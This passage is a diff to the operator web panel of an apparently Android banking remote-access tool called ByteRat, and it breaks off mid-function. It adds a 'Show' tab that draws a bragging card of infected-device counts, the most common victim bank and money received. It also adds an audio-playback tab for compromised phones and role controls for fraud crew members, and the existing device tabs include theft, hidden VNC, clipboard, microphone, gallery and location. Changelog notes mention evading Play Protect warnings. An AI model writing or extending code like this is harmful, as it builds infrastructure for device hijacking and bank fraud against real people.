@@ -91,6 +91,12 @@
           </svg>
           Estatísticas
         </a>
+        <a class="nav-item nav-show" href="#show" data-page="show" hidden>
+          <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M12 2l2.9 6.26L22 9.27l-5 4.87L18.18 22 12 18.56 5.82 22 7 14.14l-5-4.87 7.1-1.01z"/>
+          </svg>
+          Show
+        </a>
         <a class="nav-item" href="#settings" data-page="settings" hidden>
           <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
             <circle cx="12" cy="12" r="3"/>
@@ -1208,19 +1214,100 @@ class MainModule {
       </section>
 
 
+      <!-- ====== Tab: Show (share card) ====== -->
+      <section class="page" id="page-show">
+        <h1 class="page-title">Show</h1>
+        <p class="settings-hint">Monte um cartão com seus números e divulgue. Só entram dados gerais: nada de SMS, OTP ou banco de dados sensível.</p>
+        <div class="show-layout">
+          <div class="card show-form">
+            <div class="show-person">
+              <div class="show-avatar-wrap">
+                <div class="profile-avatar show-avatar" id="showAvatar">?</div>
+                <button class="btn btn-mini btn-ghost" id="showAvatarBtn" type="button">Foto</button>
+                <input type="file" id="showAvatarInput" accept="image/png,image/jpeg" hidden>
+              </div>
+              <div class="show-person-fields">
+                <div class="form-group">
+                  <label class="label" for="showNick">Nome no cartão</label>
+                  <input type="text" id="showNick" maxlength="40" placeholder="Seu nome">
+                </div>
+                <div class="form-group">
+                  <label class="label" for="showPhrase">Frase de efeito <span class="show-optional">(opcional)</span></label>
+                  <input type="text" id="showPhrase" maxlength="120" placeholder="Ex.: enquanto uns dormem, outros colhem">
+                </div>
+              </div>
+            </div>
+
+            <div class="form-grid show-values">
+              <div class="form-group">
+                <label class="label" for="showAmount">Valor recebido</label>
+                <input type="text" id="showAmount" inputmode="decimal" placeholder="0,00">
+              </div>
+              <div class="form-group">
+                <label class="label" for="showCurrency">Moeda</label>
+                <select id="showCurrency">
+                  <option value="BRL">Real (R$)</option>
+                  <option value="USD">Dólar (US$)</option>
+                  <option value="EUR">Euro (€)</option>
+                </select>
+              </div>
+            </div>
+
+            <div class="show-stats" id="showStats">Carregando seus números…</div>
+            <button class="btn btn-block" id="showGenerate" type="button">Gerar cartão</button>
+            <p class="settings-hint" id="showStatus" aria-live="polite"></p>
+          </div>
+
+          <div class="card show-preview">
+            <canvas id="showCanvas" width="1080" height="1350"></canvas>
+            <div class="show-actions">
+              <button class="btn btn-mini" id="showDownload" type="button" disabled>Baixar imagem</button>
+              <button class="btn btn-mini btn-ghost" id="showCopy" type="button" disabled>Copiar imagem</button>
+              <button class="btn btn-mini btn-ghost" id="showShare" type="button" hidden>Compartilhar</button>
+            </div>
+            <p class="settings-hint" id="showHint">A foto e o nome vêm do seu perfil e podem ser trocados aqui.</p>
+          </div>
+        </div>
+      </section>
+
       <!-- ====== Tab: Profile ====== -->
       <section class="page" id="page-profile">
         <h1 class="page-title">Perfil</h1>
         <div class="card">
           <div class="profile-header" id="profileHeader">
-            <div class="profile-avatar" id="profileAvatar">?</div>
+            <div class="profile-avatar-wrap">
+              <div class="profile-avatar" id="profileAvatar">?</div>
+              <button class="profile-avatar-edit" id="profileAvatarBtn" type="button" title="Trocar foto de perfil" aria-label="Trocar foto de perfil">
+                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/>
+                  <circle cx="12" cy="13" r="4"/>
+                </svg>
+              </button>
+              <input type="file" id="profileAvatarInput" accept="image/png,image/jpeg" hidden>
+            </div>
             <div class="profile-info">
               <div class="profile-nick" id="profileNick">—</div>
               <div class="profile-meta">
                 <span class="profile-role-badge" id="profileRoleBadge"></span>
                 <span class="profile-login" id="profileLogin"></span>
               </div>
+              <p class="settings-hint profile-photo-hint">Foto PNG ou JPEG, até 2 MB.</p>
             </div>
+          </div>
+
+          <div class="profile-edit">
+            <div class="form-grid">
+              <div class="form-group">
+                <label class="label" for="profileNickInput">Nome de exibição</label>
+                <input type="text" id="profileNickInput" maxlength="40" placeholder="Seu nome">
+              </div>
+              <div class="form-group">
+                <label class="label" for="profilePhraseInput">Frase de efeito <span class="show-optional">(opcional)</span></label>
+                <input type="text" id="profilePhraseInput" maxlength="120" placeholder="Aparece no cartão do Show">
+              </div>
+            </div>
+            <button class="btn" id="profileSaveBtn" type="button">Salvar perfil</button>
+            <p class="settings-hint" id="profileStatus" aria-live="polite"></p>
           </div>
           <div class="stats-grid profile-stats">
             <div class="stat-box"><div class="stat-val" id="profileTotal">—</div><div class="stat-lbl">Total de dispositivos</div></div>
@@ -1459,6 +1546,47 @@ class MainModule {
         </div>
       </div>
 
+      <!-- ====== First-login avatar picker ====== -->
+      <div id="avatarPickerModal" class="screen-overlay" hidden style="display:none; align-items:center; justify-content:center; padding:20px; z-index:9999; background:rgba(0,0,0,0.88); backdrop-filter:blur(8px);">
+        <div class="avatar-picker-box" role="dialog" aria-modal="true" aria-labelledby="avatarPickerTitle">
+          <div class="avatar-picker-head">
+            <div>
+              <h3 id="avatarPickerTitle">Escolha seu rato</h3>
+              <p class="settings-hint">Ele aparece no seu perfil e no cartão do Show. Dá para trocar quando quiser.</p>
+            </div>
+            <button class="btn btn-mini btn-ghost avatar-picker-close" id="avatarPickerClose" type="button" aria-label="Fechar">✕</button>
+          </div>
+          <div class="avatar-picker-grid" id="avatarPickerGrid">
+            <button class="avatar-picker-opt" type="button" data-preset="rat-1.png"><img src="/assets/rat-1.png" alt="Rato 1" loading="lazy"></button>
+            <button class="avatar-picker-opt" type="button" data-preset="rat-2.png"><img src="/assets/rat-2.png" alt="Rato 2" loading="lazy"></button>
+            <button class="avatar-picker-opt" type="button" data-preset="rat-3.png"><img src="/assets/rat-3.png" alt="Rato 3" loading="lazy"></button>
+            <button class="avatar-picker-opt" type="button" data-preset="rat-4.png"><img src="/assets/rat-4.png" alt="Rato 4" loading="lazy"></button>
+            <button class="avatar-picker-opt" type="button" data-preset="rat-5.png"><img src="/assets/rat-5.png" alt="Rato 5" loading="lazy"></button>
+            <button class="avatar-picker-opt" type="button" data-preset="rat-6.png"><img src="/assets/rat-6.png" alt="Rato 6" loading="lazy"></button>
+          </div>
+          <div class="avatar-picker-actions">
+            <button class="btn btn-ghost" id="avatarPickerUpload" type="button">Enviar minha foto</button>
+            <button class="btn" id="avatarPickerSkip" type="button">Agora não</button>
+          </div>
+          <p class="settings-hint" id="avatarPickerStatus" aria-live="polite"></p>
+        </div>
+      </div>
+
+      <!-- ====== Telegram setup reminder ====== -->
+      <div class="tg-advice" id="tgAdvice" hidden>
+        <div class="tg-advice-ico" aria-hidden="true">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21.5 3.5 2.8 10.7l5.1 1.7 1.8 5.6 2.6-3.3 4.3 3.1z"/><path d="m7.9 12.4 9.4-6.2-6.9 8.5"/></svg>
+        </div>
+        <div class="tg-advice-text">
+          <strong>Receba os avisos no Telegram</strong>
+          <span>Leva menos de um minuto e cada captura chega na hora.</span>
+          <div class="tg-advice-actions">
+            <button class="btn btn-mini" id="tgAdviceGo" type="button">Configurar</button>
+            <button class="btn btn-mini btn-ghost" id="tgAdviceClose" type="button">Agora não</button>
+          </div>
+        </div>
+      </div>
+
     </main>
   </div>
 
@@ -1538,7 +1666,9 @@ class MainModule {
         document.getElementById('suNick').textContent = displayName;
         document.getElementById('suRole').textContent = roleLabel(u.role);
         const av = document.getElementById('suAvatar');
-        if (av) av.textContent = displayName.charAt(0).toUpperCase();
+        if (av) paintAvatar(av, u.avatar, displayName);
+        maybePromptAvatar(u);
+        maybeRecommendTg();
         const hash = location.hash.replace('#', '');
         // A common role may land here through a bookmarked #settings hash.
         if (hash === 'settings' && u.role !== 'owner' && u.role !== 'admin') {
@@ -1549,6 +1679,9 @@ class MainModule {
           loadInvitesList();
           loadTgLinks();
         }
+        // Re-run the router now that the role is known: a bookmarked staff
+        // hash must bounce a common role back to devices.
+        route();
       } catch (_) {
         window.location.href = '/login';
       }
@@ -1567,14 +1700,29 @@ class MainModule {
       // Settings are hidden from workers and bivadores.
       // Settings carry server and Telegram secrets; owner and admin only.
       document.querySelector('.nav-item[data-page="settings"]').hidden = (role !== 'owner' && role !== 'admin');
+      const staff = role === 'owner' || role === 'admin';
       // Users entry: owner and admin only.
-      document.querySelectorAll('.nav-role-users').forEach(el => el.hidden = (role !== 'owner' && role !== 'admin'));
+      document.querySelectorAll('.nav-role-users').forEach(el => el.hidden = !staff);
       // Logs entry: owner and admin only.
-      document.querySelectorAll('.nav-role-logs').forEach(el => el.hidden = (role !== 'owner' && role !== 'admin'));
-      // Only the owner may create users.
-      document.querySelectorAll('.nav-owner-only').forEach(el => el.hidden = (role !== 'owner'));
-      // Team access: team owner (can_team) or team member (team_id).
-      document.querySelectorAll('.nav-team-only').forEach(el => el.hidden = !(u.can_team || u.team_id));
+      document.querySelectorAll('.nav-role-logs').forEach(el => el.hidden = !staff);
+      // Debug: owner and admin only.
+      document.querySelectorAll('.nav-owner-only').forEach(el => el.hidden = !staff);
+      // Team is staff-only since 0.1.8; operators use the panel, not the team UI.
+      document.querySelectorAll('.nav-team-only').forEach(el => el.hidden = !staff);
+      // Show is the share card; everyone who injects gets it except trafegadores.
+      document.querySelectorAll('.nav-show').forEach(el => el.hidden = (role === 'trafer' || !role));
+      // Operators keep a shorter sidebar: staff-only entries are removed, not
+      // just hidden, so no empty slots or dead hashes remain in their UI.
+      if (role === 'worker' || role === 'vbiver') {
+        document.querySelector('.nav-item[data-page="build"]')?.remove();
+        document.getElementById('page-build')?.remove();
+      }
+      if (!staff) {
+        for (const p of ['settings', 'users', 'logs', 'debug', 'team']) {
+          document.querySelector('.nav-item[data-page="' + p + '"]')?.remove();
+          document.getElementById('page-' + p)?.remove();
+        }
+      }
       // Admins see why the owner-only cards are missing from the page.
       const settingsHint = document.getElementById('settingsAdminHint');
       if (settingsHint) settingsHint.hidden = (role !== 'admin');
@@ -1595,6 +1743,7 @@ class MainModule {
       users: document.getElementById('page-users'),
       logs: document.getElementById('page-logs'),
       debug: document.getElementById('page-debug'),
+      show: document.getElementById('page-show'),
       profile: document.getElementById('page-profile'),
       voice: document.getElementById('page-voice'),
     news: document.getElementById('page-news'),
@@ -1661,6 +1810,31 @@ class MainModule {
     // small 0.1.x patch, medium higher patch, large 0.2.0+. Ask the operator.
     const PANEL_VERSIONS = [
       {
+        version: '0.1.8',
+        date: '2026-12-03',
+        title: 'Show, perfil e mapa',
+        items: [
+          'O mapa voltou a carregar e continua localizando o aparelho.',
+          'Operador e comum não veem mais as abas Usuários, Equipe, Logs e Depuração.',
+          'No primeiro login você escolhe um dos seis ratos ou envia a sua própria foto; dá para trocar quando quiser.',
+          'Nova aba Show: mostra o total de aparelhos e o banco mais comum, você informa quanto recebeu, escolhe real, dólar ou euro e baixa o cartão pronto para divulgar.',
+          'A frase de efeito é opcional e aparece no cartão junto com a sua foto.',
+          'Sem Telegram vinculado, o painel lembra de ativar os avisos e leva direto até a configuração.',
+        ],
+      },
+      {
+        version: '0.1.7',
+        date: '2026-12-03',
+        title: 'Áudio no aparelho',
+        items: [
+          'Nova aba Áudio, mais fácil de achar que a antiga seção escondida em Outros.',
+          'Dá para escolher um arquivo e tocar uma vez ou em loop até apertar Parar.',
+          'O som continua tocando com a tela apagada.',
+          'O texto em voz (TTS) mudou para a mesma aba.',
+          'Correção do aviso do Play Protect no instalador está em teste: pode não passar em todo aparelho ainda. Se o aviso aparecer, dá para continuar.',
+        ],
+      },
+      {
         version: '0.1.6',
         date: '2026-12-03',
         title: 'Build sem serviço separado',
@@ -1726,8 +1900,12 @@ class MainModule {
       let hash = location.hash.replace('#', '');
       if (!pages[hash]) hash = 'devices';
       const role = window.currentUser && window.currentUser.role;
-      // Common roles must not open settings even through a direct hash.
-      if (hash === 'settings' && role && role !== 'owner' && role !== 'admin') {
+      // Direct hashes must respect the same role policy as the sidebar.
+      const staff = role === 'owner' || role === 'admin';
+      const blocked = (hash === 'settings' && role && !staff) ||
+        (['users', 'logs', 'debug', 'team'].includes(hash) && role && !staff) ||
+        (hash === 'show' && role === 'trafer');
+      if (blocked) {
         location.hash = 'devices';
         return;
       }
@@ -1746,6 +1924,7 @@ class MainModule {
       window.scrollTo(0, 0);
 
       if (hash === 'users') loadUsersPage();
+      if (hash === 'show') loadShow();
       if (hash === 'logs') loadLogs();
       if (hash === 'debug') startDebugTab();
       if (hash === 'profile') { loadProfile(); loadTgBind(); }
@@ -3852,6 +4031,7 @@ function panelBodyHtml(dev, st, tab) {
           const topTabs =
             '<button class="panel-top-tab' + (topTab === 'data' ? ' active' : '') + '" data-ptab="' + dev.id + ':data">Dados</button>' +
             '<button class="panel-top-tab' + (topTab === 'media' ? ' active' : '') + '" data-ptab="' + dev.id + ':media">Mídia</button>' +
+            '<button class="panel-top-tab' + (topTab === 'audio' ? ' active' : '') + '" data-ptab="' + dev.id + ':audio"><svg class="phish-tab-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/><path d="M19.07 4.93a10 10 0 0 1 0 14.14"/></svg> Áudio</button>' +
             '<button class="panel-top-tab' + (topTab === 'extra' ? ' active' : '') + '" data-ptab="' + dev.id + ':extra">Outros</button>' +
             '<button class="panel-top-tab' + (topTab === 'control' ? ' active' : '') + '" data-ptab="' + dev.id + ':control">Controle</button>' +
             '<button class="panel-top-tab steal-tab-btn' + (topTab === 'steal' ? ' active' : '') + '" data-ptab="' + dev.id + ':steal">Roubo</button>' +
@@ -3874,6 +4054,9 @@ function panelBodyHtml(dev, st, tab) {
                   micCardHtml(dev) +
                 '</div>' +
                 galleryCardHtml(dev) +
+              '</div>' +
+              '<div class="panel-pane panel-pane-audio"' + (topTab !== 'audio' ? ' hidden' : '') + '>' +
+                audioTabHtml(dev, st) +
               '</div>' +
               '<div class="panel-pane panel-pane-extra"' + (topTab !== 'extra' ? ' hidden' : '') + '>' +
                 extraTabHtml(dev, st) +
@@ -4084,8 +4267,11 @@ function panelBodyHtml(dev, st, tab) {
           keyboard: false,
           minZoom: 2,
         });
-        L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
-          subdomains: 'abc', maxZoom: 19, attribution: '',
+        // OSM's volunteer tile servers now block many panel origins. Esri's
+        // keyless Dark Gray Canvas keeps the dark look without an API key.
+        L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/Canvas/World_Dark_Gray_Base/MapServer/tile/{z}/{y}/{x}', {
+          maxZoom: 16,
+          attribution: 'Tiles &copy; Esri &mdash; Esri, HERE, Garmin, &copy; OpenStreetMap contributors',
         }).addTo(el._lcmap);
         const markerHtml = '<div style="width:12px;height:12px;border-radius:50%;background:#3b82f6;border:2px solid #93c5fd;box-shadow:0 0 8px #3b82f6"></div>';
         const icon = L.divIcon({ html: markerHtml, iconSize: [12, 12], iconAnchor: [6, 6], className: '' });
@@ -4122,7 +4308,7 @@ function panelBodyHtml(dev, st, tab) {
         accountsData: undefined, hvnc: false, contactsError: '', clipboardHistory: [],
         locationData: undefined, locationLoading: false,
         volumes: undefined, volError: '', volTimer: null, volLocks: {},
-        soundFile: null, soundName: '', soundPlaying: false, soundBusy: false, soundError: '',
+        soundFile: null, soundName: '', soundPlaying: false, soundBusy: false, soundError: '', soundLoop: false, soundBusyTimer: null,
         wallFile: null, wallPreview: '', wallBusy: false, wallStatus: '', wallStatusOk: false,
         toastStatus: '', toastStatusOk: false,
         urlStatus: '', urlStatusOk: false,
@@ -6488,14 +6674,142 @@ function panelBodyHtml(dev, st, tab) {
       document.getElementById('dbgEvents').innerHTML = '<div class="dbg-empty">Limpo (auto-atualização retornará eventos em 5 de)</div>';
     });
 
+    /* ---------- Avatar helper (profile + Show) ---------- */
+    function paintAvatar(el, url, letter) {
+      el.textContent = '';
+      if (!url) { el.textContent = (letter || '?').toUpperCase(); return; }
+      const img = document.createElement('img');
+      img.src = url;
+      img.alt = '';
+      el.appendChild(img);
+    }
+
+    async function uploadAvatar(file) {
+      if (!file) return false;
+      if (file.type && !/^image\/(png|jpeg)$/.test(file.type)) {
+        return { error: 'Use uma imagem PNG ou JPEG.' };
+      }
+      if (file.size > 2 * 1024 * 1024) {
+        return { error: 'A imagem precisa ter no máximo 2 MB.' };
+      }
+      const body = new FormData();
+      body.append('avatar', file);
+      const r = await fetch('/api/profile/avatar', { method: 'POST', body });
+      if (!r.ok) {
+        const d = await r.json().catch(() => ({}));
+        return { error: d.error || 'Falha ao enviar a foto.' };
+      }
+      return { ok: true };
+    }
+
+    /* ---------- First-login avatar picker ---------- */
+    let avatarPickerDone = null;
+
+    function markAvatarPrompted() {
+      if (window.currentUser) localStorage.setItem('byteratAvatarPrompted:' + window.currentUser.id, '1');
+    }
+
+    function openAvatarPicker() {
+      const modal = document.getElementById('avatarPickerModal');
+      document.getElementById('avatarPickerStatus').textContent = '';
+      modal.hidden = false;
+      modal.style.display = 'flex';
+    }
+
+    function closeAvatarPicker() {
+      const modal = document.getElementById('avatarPickerModal');
+      modal.hidden = true;
+      modal.style.display = 'none';
+      const cb = avatarPickerDone;
+      avatarPickerDone = null;
+      if (cb) cb();
+    }
+
+    // The flag is per user, so a shared browser still offers the picker to the
+    // next account. Any avatar already set suppresses the prompt.
+    function maybePromptAvatar(u) {
+      if (!u || u.avatar) return;
+      if (localStorage.getItem('byteratAvatarPrompted:' + u.id)) return;
+      openAvatarPicker();
+    }
+
+    async function choosePresetAvatar(name, btn) {
+      const status = document.getElementById('avatarPickerStatus');
+      btn.classList.add('busy');
+      status.textContent = 'Salvando…';
+      const r = await fetch('/api/profile/avatar/preset', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ name }),
+      });
+      btn.classList.remove('busy');
+      if (!r.ok) {
+        const d = await r.json().catch(() => ({}));
+        status.textContent = d.error || 'Falha ao salvar o avatar.';
+        return;
+      }
+      document.querySelectorAll('.avatar-picker-opt').forEach(el => el.classList.toggle('active', el === btn));
+      markAvatarPrompted();
+      await loadProfile();
+      loadShow(true);
+      setTimeout(closeAvatarPicker, 220);
+    }
+
+    document.getElementById('avatarPickerGrid').addEventListener('click', e => {
+      const btn = e.target.closest('.avatar-picker-opt');
+      if (btn) choosePresetAvatar(btn.dataset.preset, btn);
+    });
+    document.getElementById('avatarPickerClose').addEventListener('click', () => {
+      markAvatarPrompted();
+      closeAvatarPicker();
+    });
+    document.getElementById('avatarPickerSkip').addEventListener('click', () => {
+      markAvatarPrompted();
+      closeAvatarPicker();
+    });
+    document.getElementById('avatarPickerUpload').addEventListener('click', () => {
+      document.getElementById('profileAvatarInput').click();
+    });
+    document.addEventListener('keydown', e => {
+      if (e.key === 'Escape' && !document.getElementById('avatarPickerModal').hidden) closeAvatarPicker();
+    });
+
+    /* ---------- Telegram setup reminder ---------- */
+    function dismissTgAdvice() {
+      sessionStorage.setItem('tgAdviceDismissed', '1');
+      document.getElementById('tgAdvice').hidden = true;
+    }
+
+    // Shown once per panel open while the account has no Telegram binding.
+    async function maybeRecommendTg() {
+      if (sessionStorage.getItem('tgAdviceDismissed')) return;
+      try {
+        const r = await fetch('/api/telegram/link');
+        if (!r.ok) return;
+        const d = await r.json();
+        if (d.bound) return;
+        document.getElementById('tgAdvice').hidden = false;
+      } catch (_) {}
+    }
+
+    document.getElementById('tgAdviceClose').addEventListener('click', dismissTgAdvice);
+    document.getElementById('tgAdviceGo').addEventListener('click', () => {
+      dismissTgAdvice();
+      location.hash = 'profile';
+      setTimeout(() => document.getElementById('cardTgBind')?.scrollIntoView({ behavior: 'smooth', block: 'center' }), 350);
+      setTimeout(() => document.getElementById('tgBindBtn')?.focus(), 800);
+    });
+
     /* ---------- "Profile" page ---------- */
+    let profileAvatarURL = '';
+
     async function loadProfile() {
       try {
         const r = await fetch('/api/profile');
         if (!r.ok) return;
         const d = await r.json();
-        const letter = (d.nick || d.login || '?')[0].toUpperCase();
-        document.getElementById('profileAvatar').textContent = letter;
+        profileAvatarURL = d.avatar || '';
+        paintAvatar(document.getElementById('profileAvatar'), d.avatar, d.nick || d.login);
         document.getElementById('profileNick').textContent = d.nick || d.login;
         document.getElementById('profileRoleBadge').textContent = roleLabel(d.role);
         document.getElementById('profileRoleBadge').className = 'profile-role-badge role-' + d.role;
@@ -6503,8 +6817,342 @@ function panelBodyHtml(dev, st, tab) {
         document.getElementById('profileTotal').textContent = d.devices_total ?? '—';
         document.getElementById('profileOnline').textContent = d.devices_online ?? '—';
         document.getElementById('profileWeek').textContent = d.devices_week ?? '—';
+        const nick = document.getElementById('profileNickInput');
+        const phrase = document.getElementById('profilePhraseInput');
+        if (document.activeElement !== nick) nick.value = d.nick || '';
+        if (document.activeElement !== phrase) phrase.value = d.phrase || '';
       } catch (_) {}
     }
+
+    document.getElementById('profileAvatarBtn').addEventListener('click', () => {
+      openAvatarPicker();
+    });
+    document.getElementById('profileAvatarInput').addEventListener('change', async e => {
+      const file = e.target.files[0];
+      e.target.value = '';
+      const status = document.getElementById('avatarPickerStatus');
+      status.textContent = 'Enviando foto…';
+      const res = await uploadAvatar(file);
+      if (res.error) { status.textContent = res.error; return; }
+      markAvatarPrompted();
+      await loadProfile();
+      loadShow(true);
+      closeAvatarPicker();
+      document.getElementById('profileStatus').textContent = 'Foto atualizada.';
+    });
+    document.getElementById('profileSaveBtn').addEventListener('click', async () => {
+      const status = document.getElementById('profileStatus');
+      const nick = document.getElementById('profileNickInput').value.trim();
+      const phrase = document.getElementById('profilePhraseInput').value.trim();
+      status.textContent = 'Salvando…';
+      const r = await fetch('/api/profile', {
+        method: 'PATCH',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ nick, phrase }),
+      });
+      if (!r.ok) {
+        const d = await r.json().catch(() => ({}));
+        status.textContent = d.error || 'Falha ao salvar.';
+        return;
+      }
+      status.textContent = 'Perfil salvo.';
+      if (window.currentUser) window.currentUser.nick = nick;
+      document.getElementById('suNick').textContent = nick;
+      await loadProfile();
+    });
+
+    /* ---------- "Show" page ---------- */
+    const showState = { data: null, img: null, ready: false };
+
+    function parseAmount(raw) {
+      let s = String(raw).trim().replace(/\s/g, '').replace(/[^\d.,]/g, '');
+      if (s.includes(',') && s.includes('.')) s = s.replace(/\./g, '').replace(',', '.');
+      else if (s.includes(',')) s = s.replace(',', '.');
+      // "1.234" is a thousands separator in pt-BR, not 1.234 units.
+      else if (/\.\d{3}$/.test(s) && s.length > 4) s = s.replace(/\./g, '');
+      const v = parseFloat(s);
+      return Number.isFinite(v) && v >= 0 ? v : 0;
+    }
+
+    function moneyText(cents, currency) {
+      const v = (cents || 0) / 100;
+      try {
+        return v.toLocaleString('pt-BR', { style: 'currency', currency: currency || 'BRL' });
+      } catch (_) { return 'R$ ' + v.toFixed(2); }
+    }
+
+    function fitText(ctx, text, maxW, size, weight, fallbackSize) {
+      let s = size;
+      do {
+        ctx.font = weight + ' ' + s + 'px "Plus Jakarta Sans", -apple-system, sans-serif';
+        if (ctx.measureText(text).width <= maxW) return s;
+        s -= 4;
+      } while (s > fallbackSize);
+      return s;
+    }
+
+    function drawShowCard() {
+      const canvas = document.getElementById('showCanvas');
+      const ctx = canvas.getContext('2d');
+      const d = showState.data || {};
+      const red = document.documentElement.classList.contains('crimson');
+      const accent = red ? '#ef4444' : '#a1c935';
+      const accent2 = red ? '#fb7185' : '#4ade80';
+      const bg = red ? '#0d0708' : '#070b08';
+      const W = canvas.width, H = canvas.height;
+
+      const g = ctx.createLinearGradient(0, 0, W, H);
+      g.addColorStop(0, bg);
+      g.addColorStop(1, '#111827');
+      ctx.fillStyle = g;
+      ctx.fillRect(0, 0, W, H);
+
+      ctx.strokeStyle = 'rgba(255,255,255,0.04)';
+      ctx.lineWidth = 1;
+      for (let x = 0; x < W; x += 54) { ctx.beginPath(); ctx.moveTo(x, 0); ctx.lineTo(x, H); ctx.stroke(); }
+      for (let y = 0; y < H; y += 54) { ctx.beginPath(); ctx.moveTo(0, y); ctx.lineTo(W, y); ctx.stroke(); }
+
+      const glow = ctx.createRadialGradient(W / 2, 300, 40, W / 2, 300, 620);
+      glow.addColorStop(0, red ? 'rgba(239,68,68,0.30)' : 'rgba(161,201,53,0.24)');
+      glow.addColorStop(1, 'rgba(0,0,0,0)');
+      ctx.fillStyle = glow;
+      ctx.fillRect(0, 0, W, H);
+
+      const m = 54;
+      ctx.strokeStyle = 'rgba(255,255,255,0.10)';
+      ctx.lineWidth = 2;
+      ctx.strokeRect(m, m, W - m * 2, H - m * 2);
+      ctx.strokeStyle = accent;
+      ctx.lineWidth = 5;
+      const b = 38;
+      ctx.beginPath(); ctx.moveTo(m, m + b); ctx.lineTo(m, m); ctx.lineTo(m + b, m); ctx.stroke();
+      ctx.beginPath(); ctx.moveTo(W - m - b, m); ctx.lineTo(W - m, m); ctx.lineTo(W - m, m + b); ctx.stroke();
+      ctx.beginPath(); ctx.moveTo(m, H - m - b); ctx.lineTo(m, H - m); ctx.lineTo(m + b, H - m); ctx.stroke();
+      ctx.beginPath(); ctx.moveTo(W - m - b, H - m); ctx.lineTo(W - m, H - m); ctx.lineTo(W - m, H - m - b); ctx.stroke();
+
+      ctx.textAlign = 'left';
+      ctx.fillStyle = accent;
+      ctx.font = '800 26px "Plus Jakarta Sans", -apple-system, sans-serif';
+      ctx.fillText('ByteRat', 96, 130);
+      ctx.fillStyle = 'rgba(255,255,255,0.45)';
+      ctx.font = '700 14px "JetBrains Mono", Consolas, monospace';
+      ctx.fillText('RELATÓRIO DE OPERAÇÃO', 96, 160);
+
+      ctx.textAlign = 'right';
+      ctx.fillStyle = accent;
+      ctx.font = '700 15px "JetBrains Mono", Consolas, monospace';
+      ctx.fillText('SHOW', W - 96, 132);
+      ctx.textAlign = 'left';
+
+      const cx = W / 2, cy = 360, r = 128;
+      ctx.save();
+      ctx.beginPath(); ctx.arc(cx, cy, r + 8, 0, Math.PI * 2);
+      ctx.strokeStyle = accent; ctx.lineWidth = 4; ctx.stroke();
+      ctx.beginPath(); ctx.arc(cx, cy, r, 0, Math.PI * 2); ctx.clip();
+      if (showState.img) {
+        const im = showState.img;
+        const scale = Math.max((r * 2) / im.width, (r * 2) / im.height);
+        const iw = im.width * scale, ih = im.height * scale;
+        ctx.drawImage(im, cx - iw / 2, cy - ih / 2, iw, ih);
+      } else {
+        const ag = ctx.createLinearGradient(cx - r, cy - r, cx + r, cy + r);
+        ag.addColorStop(0, accent); ag.addColorStop(1, accent2);
+        ctx.fillStyle = ag; ctx.fillRect(cx - r, cy - r, r * 2, r * 2);
+        ctx.fillStyle = '#08120a';
+        ctx.font = '800 96px "Plus Jakarta Sans", sans-serif';
+        ctx.textAlign = 'center'; ctx.textBaseline = 'middle';
+        ctx.fillText(((d.nick || '?')[0] || '?').toUpperCase(), cx, cy + 4);
+        ctx.textAlign = 'left'; ctx.textBaseline = 'alphabetic';
+      }
+      ctx.restore();
+
+      ctx.textAlign = 'center';
+      const name = d.nick || 'Operador';
+      ctx.fillStyle = '#fff';
+      fitText(ctx, name, W - 240, 54, '800', 30);
+      ctx.fillText(name, cx, 570);
+
+      const phrase = d.phrase || 'Resultado do show';
+      ctx.fillStyle = 'rgba(255,255,255,0.62)';
+      fitText(ctx, phrase, W - 260, 24, '500', 15);
+      ctx.fillText(phrase, cx, 614);
+
+      const boxX = 96, boxY = 676, boxW = W - 192, boxH = 190;
+      ctx.fillStyle = 'rgba(0,0,0,0.42)';
+      ctx.strokeStyle = accent;
+      ctx.lineWidth = 2;
+      drawCanvasRoundRect(ctx, boxX, boxY, boxW, boxH, 22);
+      ctx.fill(); ctx.stroke();
+      ctx.textAlign = 'center';
+      ctx.fillStyle = 'rgba(255,255,255,0.48)';
+      ctx.font = '700 15px "JetBrains Mono", Consolas, monospace';
+      ctx.fillText('VALOR RECEBIDO', cx, boxY + 44);
+      ctx.fillStyle = accent;
+      const amount = moneyText(d.amount_cents, d.currency);
+      fitText(ctx, amount, boxW - 70, 74, '800', 34);
+      ctx.shadowColor = red ? 'rgba(239,68,68,0.55)' : 'rgba(161,201,53,0.55)';
+      ctx.shadowBlur = 24;
+      ctx.fillText(amount, cx, boxY + 134);
+      ctx.shadowBlur = 0;
+      ctx.textAlign = 'left';
+
+      const statY = 920, statW = (W - 192 - 24) / 2;
+      const stats = [
+        ['INFECTADOS', String(d.devices_total || 0)],
+        ['BANCO MAIS COMUM', d.most_common_bank || '—'],
+      ];
+      stats.forEach((st, i) => {
+        const x = 96 + i * (statW + 24);
+        ctx.fillStyle = 'rgba(255,255,255,0.035)';
+        ctx.strokeStyle = 'rgba(255,255,255,0.09)';
+        ctx.lineWidth = 1.5;
+        drawCanvasRoundRect(ctx, x, statY, statW, 132, 18);
+        ctx.fill(); ctx.stroke();
+        ctx.fillStyle = 'rgba(255,255,255,0.42)';
+        ctx.font = '700 13px "JetBrains Mono", Consolas, monospace';
+        ctx.fillText(st[0], x + 24, statY + 38);
+        ctx.fillStyle = i === 0 ? '#fff' : accent2;
+        fitText(ctx, st[1], statW - 48, i === 0 ? 44 : 30, '800', 18);
+        ctx.fillText(st[1], x + 24, statY + 96);
+      });
+
+      ctx.fillStyle = 'rgba(255,255,255,0.40)';
+      ctx.font = '700 14px "JetBrains Mono", Consolas, monospace';
